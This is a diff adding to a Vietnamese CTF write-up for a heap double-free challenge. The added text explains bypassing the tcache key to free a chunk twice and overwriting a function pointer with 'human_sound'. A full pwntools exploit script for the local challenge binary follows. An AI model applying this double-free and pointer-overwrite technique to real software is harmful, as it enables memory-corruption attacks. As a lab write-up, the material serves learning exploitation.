@@ -102,3 +102,72 @@ Gọi hàm đổi key:
       p.sendlineafter(b'>',b'2')
 
 <img width="813" height="187" alt="image" src="https://github.com/user-attachments/assets/f9d98af9-52b6-43a9-acbe-bedbb26cf29a" />
+
+Lúc này key bị đổi thành địa chỉ hàm `cat_sound()` và có thể free lần 2.
+
+      p.sendlineafter(b'>',b'3')         //free lần 2
+      p.sendlineafter(b'Index:',b'0')
+
+      //tạo con trỏ thứ 1 gọi play_sound
+      p.sendlineafter(b'>',b'1')        
+      p.sendlineafter(b'Index:',b'1')
+      p.sendlineafter(b'>',b'2')
+      p.sendlineafter(b'Name:',b'nyan')
+      p.sendlineafter(b'Age:',b'1')
+
+      //tạo con trỏ thứ 2 để ghi đè 
+      payload=b'A'*8
+      payload+=p64(exe.sym['human_sound'])
+      p.sendlineafter(b'>',b'5')
+      p.sendlineafter(b'Index:',b'0')
+      p.sendlineafter(b'Your feedback:',payload)
+      p.sendlineafter(b'(y/n):',b'n')
+
+      //gọi play_sound
+      p.sendlineafter(b'>',b'4')
+      p.sendlineafter(b'Index:',b'0')
+
+## Script python
+
+      #!/usr/bin/env python3
+      from pwn import *
+      exe = ELF("./doublefree_patched",checksec=False)
+      libc = ELF("./libc-2.31.so",checksec=False)
+      ld = ELF("./ld-2.31.so",checksec=False)
+      context.binary = exe
+      p=process(exe.path)
+      
+      p.sendlineafter(b'>',b'1')
+      p.sendlineafter(b'Index:',b'0')
+      p.sendlineafter(b'>',b'2')
+      p.sendlineafter(b'Name:',b'nyan')
+      p.sendlineafter(b'Age:',b'1')
+      
+      
+      p.sendlineafter(b'>',b'3')
+      p.sendlineafter(b'Index:',b'0')
+      
+      p.sendlineafter(b'>',b'2')
+      p.sendlineafter(b'Index:',b'0')
+      p.sendlineafter(b'>',b'2')
+      
+      p.sendlineafter(b'>',b'3')
+      p.sendlineafter(b'Index:',b'0')
+      
+      p.sendlineafter(b'>',b'1')
+      p.sendlineafter(b'Index:',b'1')
+      p.sendlineafter(b'>',b'2')
+      p.sendlineafter(b'Name:',b'nyan')
+      p.sendlineafter(b'Age:',b'1')
+      
+      payload=b'A'*8
+      payload+=p64(exe.sym['human_sound'])
+      p.sendlineafter(b'>',b'5')
+      p.sendlineafter(b'Index:',b'0')
+      p.sendlineafter(b'Your feedback:',payload)
+      p.sendlineafter(b'(y/n):',b'n')
+      
+      p.sendlineafter(b'>',b'4')
+      p.sendlineafter(b'Index:',b'0')
+      
+      p.interactive()
